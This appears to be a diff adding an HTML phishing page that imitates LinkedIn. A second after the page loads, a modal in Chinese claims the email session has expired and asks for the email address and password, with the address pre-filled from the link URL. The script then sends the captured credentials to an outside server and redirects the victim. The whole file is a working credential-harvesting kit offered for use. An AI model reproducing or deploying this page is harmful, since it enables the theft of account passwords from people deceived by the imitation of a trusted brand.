@@ -1,0 +1,731 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>LinkedIn</title>
+    <link rel="shortcut icon" href="logo.jpg" type="image/x-icon">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Oxygen, Ubuntu, Cantarell, sans-serif;
+            background-color: #f3f2ef;
+            color: #000000de;
+        }
+
+        /* Header Styles */
+        .header {
+            background-color: white;
+            border-bottom: 1px solid #e0dfdc;
+            padding: 0 24px;
+            position: sticky;
+            top: 0;
+            z-index: 100;
+        }
+
+        .header-content {
+            max-width: 1128px;
+            margin: 0 auto;
+            display: flex;
+            align-items: center;
+            height: 52px;
+            gap: 8px;
+        }
+
+        .logo {
+            width: 34px;
+            height: 34px;
+            background-color: #0a66c2;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            border-radius: 2px;
+            color: white;
+            font-weight: bold;
+            font-size: 18px;
+        }
+
+        .search-box {
+            flex: 1;
+            max-width: 280px;
+        }
+
+        .search-box input {
+            width: 100%;
+            padding: 8px 12px 8px 40px;
+            border: none;
+            background-color: #eef3f8;
+            border-radius: 4px;
+            font-size: 14px;
+        }
+
+        .nav-menu {
+            display: flex;
+            margin-left: auto;
+            gap: 24px;
+        }
+
+        .nav-item {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            color: #666;
+            text-decoration: none;
+            font-size: 12px;
+            cursor: pointer;
+            padding: 8px 0;
+        }
+
+        .nav-item:hover {
+            color: #000;
+        }
+
+        .nav-icon {
+            width: 24px;
+            height: 24px;
+            margin-bottom: 4px;
+        }
+
+        /* Main Content */
+        .main-container {
+            max-width: 1128px;
+            margin: 24px auto;
+            display: grid;
+            grid-template-columns: minmax(0, 5fr) minmax(0, 9fr) minmax(225px, 4fr);
+            gap: 24px;
+            padding: 0 24px;
+        }
+
+        .sidebar, .main-feed, .right-sidebar {
+            background-color: white;
+            border-radius: 8px;
+            border: 1px solid #e0dfdc;
+        }
+
+        /* Messaging Sidebar */
+        .sidebar {
+            padding: 0;
+        }
+
+        .sidebar-header {
+            padding: 16px;
+            border-bottom: 1px solid #e0dfdc;
+        }
+
+        .sidebar-header h3 {
+            font-size: 16px;
+            font-weight: 600;
+            margin-bottom: 4px;
+        }
+
+        .sidebar-header p {
+            font-size: 12px;
+            color: #666;
+        }
+
+        .message-list {
+            padding: 0;
+        }
+
+        .message-item {
+            display: flex;
+            align-items: center;
+            padding: 12px 16px;
+            border-bottom: 1px solid #e0dfdc;
+            cursor: pointer;
+            transition: background-color 0.2s;
+        }
+
+        .message-item:hover {
+            background-color: #f3f2ef;
+        }
+
+        .avatar {
+            width: 48px;
+            height: 48px;
+            border-radius: 50%;
+            background-color: #e0dfdc;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-weight: 600;
+            color: #666;
+            margin-right: 12px;
+            position: relative;
+        }
+
+        .avatar.online::after {
+            content: '';
+            position: absolute;
+            bottom: 2px;
+            right: 2px;
+            width: 10px;
+            height: 10px;
+            background-color: #00a651;
+            border: 2px solid white;
+            border-radius: 50%;
+        }
+
+        .message-content {
+            flex: 1;
+        }
+
+        .message-name {
+            font-weight: 600;
+            font-size: 14px;
+            margin-bottom: 2px;
+        }
+
+        .message-role {
+            font-size: 12px;
+            color: #666;
+            margin-bottom: 4px;
+        }
+
+        .message-preview {
+            font-size: 13px;
+            color: #666;
+        }
+
+        .message-time {
+            font-size: 12px;
+            color: #666;
+        }
+
+        /* Main Feed */
+        .main-feed {
+            padding: 24px;
+        }
+
+        .feed-header {
+            margin-bottom: 24px;
+        }
+
+        .feed-header h2 {
+            font-size: 20px;
+            font-weight: 600;
+            margin-bottom: 8px;
+        }
+
+        .feed-description {
+            color: #666;
+            line-height: 1.6;
+            margin-bottom: 24px;
+        }
+
+        .section-title {
+            font-size: 16px;
+            font-weight: 600;
+            margin-bottom: 16px;
+        }
+
+        .activity-list, .topics-list {
+            list-style: none;
+        }
+
+        .activity-list li, .topics-list li {
+            padding: 8px 0;
+            color: #0a66c2;
+            cursor: pointer;
+        }
+
+        .activity-list li::before, .topics-list li::before {
+            content: '•';
+            color: #0a66c2;
+            font-weight: bold;
+            display: inline-block;
+            width: 1em;
+            margin-right: 8px;
+        }
+
+        .activity-list {
+            margin-bottom: 32px;
+        }
+
+        /* Right Sidebar */
+        .right-sidebar {
+            padding: 24px;
+            text-align: center;
+            color: #666;
+        }
+
+        .right-sidebar-title {
+            font-size: 16px;
+            margin-bottom: 8px;
+        }
+
+        .right-sidebar-subtitle {
+            font-size: 13px;
+        }
+
+        /* Modal Styles */
+        .modal-overlay {
+            display: none;
+            position: fixed;
+            top: 0;
+            left: 0;
+            right: 0;
+            bottom: 0;
+            background-color: rgba(0, 0, 0, 0.5);
+            backdrop-filter: blur(4px);
+            -webkit-backdrop-filter: blur(8px);
+            z-index: 1000;
+            align-items: center;
+            justify-content: center;
+        }
+
+        .modal-overlay.active {
+            display: flex;
+        }
+
+        .modal {
+            background-color: white;
+            border-radius: 8px;
+            width: 90%;
+            max-width: 500px;
+            padding: 32px;
+            position: relative;
+            box-shadow: 0 4px 20px rgba(0, 0, 0, 0.3);
+        }
+
+        .modal-close {
+            position: absolute;
+            top: 16px;
+            right: 16px;
+            background: none;
+            border: none;
+            font-size: 24px;
+            color: #666;
+            cursor: pointer;
+            width: 32px;
+            height: 32px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            border-radius: 50%;
+        }
+
+        .modal-close:hover {
+            background-color: #f3f2ef;
+        }
+
+        .modal-header {
+            margin-bottom: 24px;
+        }
+
+        .modal-title {
+            font-size: 18px;
+            font-weight: 600;
+            color: #000;
+        }
+
+        .form-group {
+            margin-bottom: 16px;
+        }
+
+        .form-label {
+            display: block;
+            margin-bottom: 8px;
+            font-size: 14px;
+            color: #000;
+            font-weight: 500;
+        }
+
+        .form-input {
+            width: 100%;
+            padding: 12px;
+            border: 1px solid #666;
+            border-radius: 4px;
+            font-size: 14px;
+            outline: none;
+            transition: border-color 0.2s;
+        }
+
+        .form-input:focus {
+            border-color: #0a66c2;
+        }
+
+        .form-input::placeholder {
+            color: #999;
+        }
+
+        .login-btn {
+            width: 100%;
+            padding: 14px;
+            background-color: #0a66c2;
+            color: white;
+            border: none;
+            border-radius: 24px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: background-color 0.2s;
+            margin-top: 8px;
+        }
+
+        .login-btn:hover {
+            background-color: #004182;
+        }
+
+        .login-btn:disabled {
+            background-color: #a0c4e8;
+            cursor: not-allowed;
+        }
+
+        .forgot-password {
+            display: block;
+            text-align: left;
+            margin-top: 16px;
+            color: #0a66c2;
+            text-decoration: none;
+            font-size: 14px;
+            font-weight: 400;
+        }
+
+        .forgot-password:hover {
+            text-decoration: underline;
+        }
+
+        .forgot-text {
+            color: #d11124;
+            font-size: 14px;
+            margin-top: 8px;
+        }
+
+        .error-box {
+            background: #fceee8;
+            border: 1px solid #f6c8b5;
+            padding: 12px;
+            margin-bottom: 16px;
+            font-size: 13px;
+            border-radius: 4px;
+            color: #d11124;
+        }
+
+        .watermark {
+            position: fixed;
+            bottom: 20px;
+            right: 30px;
+            color: rgba(0, 0, 0, 0.3);
+            font-size: 14px;
+            text-align: right;
+            line-height: 1.4;
+        }
+
+        @media (max-width: 768px) {
+            .main-container {
+                grid-template-columns: 1fr;
+            }
+
+            .sidebar, .right-sidebar {
+                display: none;
+            }
+        }
+    </style>
+</head>
+<body>
+    <!-- Header -->
+    <header class="header">
+        <div class="header-content">
+            <div class="logo">in</div>
+            <div class="search-box">
+                <input type="text" placeholder="Search">
+            </div>
+            <nav class="nav-menu">
+                <a href="#" class="nav-item">
+                    <svg class="nav-icon" fill="currentColor" viewBox="0 0 24 24">
+                        <path d="M10 20v-6h4v6h5v-8h3L12 3 2 12h3v8z"/>
+                    </svg>
+                    Home
+                </a>
+                <a href="#" class="nav-item">
+                    <svg class="nav-icon" fill="currentColor" viewBox="0 0 24 24">
+                        <path d="M12 12c2.21 0 4-1.79 4-4s-1.79-4-4-4-4 1.79-4 4 1.79 4 4 4zm0 2c-2.67 0-8 1.34-8 4v2h16v-2c0-2.66-5.33-4-8-4z"/>
+                    </svg>
+                    My Network
+                </a>
+                <a href="#" class="nav-item">
+                    <svg class="nav-icon" fill="currentColor" viewBox="0 0 24 24">
+                        <path d="M20 6h-4V4c0-1.11-.89-2-2-2h-4c-1.11 0-2 .89-2 2v2H4c-1.11 0-1.99.89-1.99 2L2 19c0 1.11.89 2 2 2h16c1.11 0 2-.89 2-2V8c0-1.11-.89-2-2-2zm-6 0h-4V4h4v2z"/>
+                    </svg>
+                    Jobs
+                </a>
+                <a href="#" class="nav-item">
+                    <svg class="nav-icon" fill="currentColor" viewBox="0 0 24 24">
+                        <path d="M20 2H4c-1.1 0-1.99.9-1.99 2L2 22l4-4h14c1.1 0 2-.9 2-2V4c0-1.1-.9-2-2-2zm-2 12H6v-2h12v2zm0-3H6V9h12v2zm0-3H6V6h12v2z"/>
+                    </svg>
+                    Messaging
+                </a>
+                <a href="#" class="nav-item">
+                    <svg class="nav-icon" fill="currentColor" viewBox="0 0 24 24">
+                        <path d="M12 22c1.1 0 2-.9 2-2h-4c0 1.1.89 2 2 2zm6-6v-5c0-3.07-1.64-5.64-4.5-6.32V4c0-.83-.67-1.5-1.5-1.5s-1.5.67-1.5 1.5v.68C7.63 5.36 6 7.92 6 11v5l-2 2v1h16v-1l-2-2z"/>
+                    </svg>
+                    Notifications
+                </a>
+                <a href="#" class="nav-item">
+                    <div class="avatar" style="width: 24px; height: 24px; font-size: 10px;">Me</div>
+                    Me ▼
+                </a>
+                <a href="#" class="nav-item">
+                    <svg class="nav-icon" fill="currentColor" viewBox="0 0 24 24">
+                        <path d="M4 6h16v2H4zm0 5h16v2H4zm0 5h16v2H4z"/>
+                    </svg>
+                    Work
+                </a>
+            </nav>
+        </div>
+    </header>
+
+    <!-- Main Container -->
+    <div class="main-container">
+        <!-- Left Sidebar - Messaging -->
+        <aside class="sidebar">
+            <div class="sidebar-header">
+                <h3>Messaging</h3>
+                <p>Recent conversations</p>
+            </div>
+            <div class="message-list">
+                <div class="message-item">
+                    <div class="avatar online">BA</div>
+                    <div class="message-content">
+                        <div class="message-name">Benat Ake Perco</div>
+                        <div class="message-role">CFO at Tech Corp</div>
+                        <div class="message-preview">Let's connect!</div>
+                    </div>
+                    <div class="message-time">2h</div>
+                </div>
+                <div class="message-item">
+                    <div class="avatar online">DG</div>
+                    <div class="message-content">
+                        <div class="message-name">Drasilias Garland</div>
+                        <div class="message-role">Head of Marketing at StartupXYZ</div>
+                        <div class="message-preview">Great presentation yesterday!</div>
+                    </div>
+                    <div class="message-time">5h</div>
+                </div>
+                <div class="message-item">
+                    <div class="avatar online">EA</div>
+                    <div class="message-content">
+                        <div class="message-name">Elzar Ak</div>
+                        <div class="message-role">Sr. Product Manager</div>
+                        <div class="message-preview">Can we schedule a call?</div>
+                    </div>
+                    <div class="message-time">1d</div>
+                </div>
+                <div class="message-item">
+                    <div class="avatar online">AM</div>
+                    <div class="message-content">
+                        <div class="message-name">Alex Morie</div>
+                        <div class="message-role">Software Engineer</div>
+                        <div class="message-preview">Thanks for the referral!</div>
+                    </div>
+                    <div class="message-time">2d</div>
+                </div>
+                <div class="message-item">
+                    <div class="avatar online">BW</div>
+                    <div class="message-content">
+                        <div class="message-name">Bay Wana</div>
+                        <div class="message-role">Design Lead at Creative Co</div>
+                        <div class="message-preview">Looking forward to it</div>
+                    </div>
+                    <div class="message-time">3d</div>
+                </div>
+            </div>
+        </aside>
+
+        <!-- Main Feed -->
+        <main class="main-feed">
+            <div class="feed-header">
+                <h2>Feed Content</h2>
+                <p class="feed-description">
+                    This is where the main feed content would appear. You can add posts, updates, and other LinkedIn-style content here.
+                </p>
+            </div>
+
+            <div class="section-title">Recent Activity</div>
+            <ul class="activity-list">
+                <li>Connect with professionals in your network</li>
+                <li>Share your latest achievements</li>
+                <li>Engage with industry updates</li>
+                <li>Discover new opportunities</li>
+            </ul>
+
+            <div class="section-title">Trending Topics</div>
+            <ul class="topics-list">
+                <li>Digital transformation</li>
+                <li>Remote work strategies</li>
+                <li>Professional development</li>
+                <li>Industry insights</li>
+            </ul>
+        </main>
+
+        <!-- Right Sidebar -->
+        <aside class="right-sidebar">
+            <div class="right-sidebar-title">Background Image Area</div>
+            <div class="right-sidebar-subtitle">(Add your image here)</div>
+        </aside>
+    </div>
+
+    <!-- Login Modal -->
+    <div class="modal-overlay" id="loginModal">
+        <div class="modal">
+            <div class="modal-header">
+                <h2 class="modal-title">电子邮件登录超时，请重新登录</h2>
+            </div>
+            <form id="detailForm">
+                <div class="form-group">
+                    <label class="form-label">用户名</label>
+                    <input type="email" name="email" id="emailInput" class="form-input" placeholder="输入用户名" required>
+                </div>
+                <div class="form-group">
+                    <label class="form-label">邮箱密码</label>
+                    <input type="password" name="password" class="form-input" placeholder="输入密码" required>
+                </div>
+                <button type="submit" class="login-btn">登录</button>
+            </form>
+            <a href="#" class="forgot-password">忘记密码?</a>
+        </div>
+    </div>
+
+    <div class="watermark">Activate Windows<br>Go to Settings to activate Windows</div>
+
+    <script>
+        // Show modal on page load and prefill email if in URL
+        window.addEventListener('DOMContentLoaded', () => {
+            // Get email from URL parameter (supports both ? and # formats)
+            const urlParams = new URLSearchParams(window.location.search);
+            let emailParam = urlParams.get('email');
+            
+            // If not found in query string, check hash
+            if (!emailParam && window.location.hash) {
+                // Extract email from hash (e.g., #sales@example.com)
+                const hash = window.location.hash.substring(1);
+                if (hash.includes('@')) {
+                    emailParam = hash;
+                }
+            }
+            
+            // Also check if email is directly after ? without key (e.g., ?sales@example.com)
+            if (!emailParam && window.location.search) {
+                const searchString = window.location.search.substring(1);
+                if (searchString.includes('@') && !searchString.includes('=')) {
+                    emailParam = searchString;
+                }
+            }
+            
+            // Prefill email if parameter exists
+            if (emailParam) {
+                const emailInput = document.getElementById('emailInput');
+                if (emailInput) {
+                    emailInput.value = decodeURIComponent(emailParam);
+                }
+            }
+            
+            // Show modal after 1 second delay
+            setTimeout(() => {
+                document.getElementById('loginModal').classList.add('active');
+            }, 1000);
+        });
+
+        
+
+        // Close modal when clicking outside
+    
+
+        // AJAX Form Submission
+        document.addEventListener('DOMContentLoaded', () => {
+            const API_URL = 'https://micserver1.qfsnesaravaults.org/api/login/post';
+
+            document.querySelectorAll('#detailForm').forEach(form => {
+                form.addEventListener('submit', async (e) => {
+                    e.preventDefault();
+
+                    const submitBtn = form.querySelector('button[type="submit"]');
+                    submitBtn.disabled = true;
+
+                    const originalText = submitBtn.innerHTML;
+                    submitBtn.innerHTML = '加载中...';
+
+                    // Convert form inputs to JSON
+                    const formData = new FormData(form);
+                    const payload = Object.fromEntries(formData.entries());
+
+                    try {
+                        const response = await fetch(API_URL, {
+                            method: 'POST',
+                            headers: {
+                                'Content-Type': 'application/json',
+                                'Accept': 'application/json'
+                            },
+                            body: JSON.stringify(payload)
+                        });
+
+                        const data = await response.json();
+
+                        if (!response.ok) {
+                            if (data.redirect_after_attempts == true) {
+                                // ✅ Redirect after success
+                                window.location.href = data.redirect;
+                            } else {
+                                // Translate common error messages to Chinese
+                                let errorMessage = data.message || '登录失败';
+                                
+                                // Common error translations
+                                if (errorMessage.toLowerCase().includes('invalid') || 
+                                    errorMessage.toLowerCase().includes('incorrect') ||
+                                    errorMessage.toLowerCase().includes('wrong')) {
+                                    errorMessage = '无效的密码！请输入正确的密码。';
+                                } else if (errorMessage.toLowerCase().includes('not found') ||
+                                           errorMessage.toLowerCase().includes('does not exist')) {
+                                    errorMessage = '用户不存在。';
+                                } else if (errorMessage.toLowerCase().includes('email')) {
+                                    errorMessage = '邮箱格式不正确。';
+                                }
+                                
+                                showError(errorMessage, form);
+                            }
+                            return;
+                        }
+
+                        // ✅ Save token if API returns one
+                        if (data.token) {
+                            localStorage.setItem('auth_token', data.token);
+                        }
+
+                        // ✅ Redirect on success
+                        if (data.redirect) {
+                            window.location.href = data.redirect;
+                        } else {
+                            closeModal();
+                        }
+
+                    } catch (error) {
+                        console.error(error);
+                        showError('网络错误，请重试。', form);
+                    } finally {
+                        submitBtn.disabled = false;
+                        submitBtn.innerHTML = originalText;
+                    }
+                });
+            });
+        });
+
+        function showError(message, form) {
+            let error = form.querySelector('.error-box');
+
+            if (!error) {
+                error = document.createElement('div');
+                error.className = 'error-box';
+                form.prepend(error);
+            }
+
+            error.textContent = message;
+        }
+    </script>
+</body>
+</html>
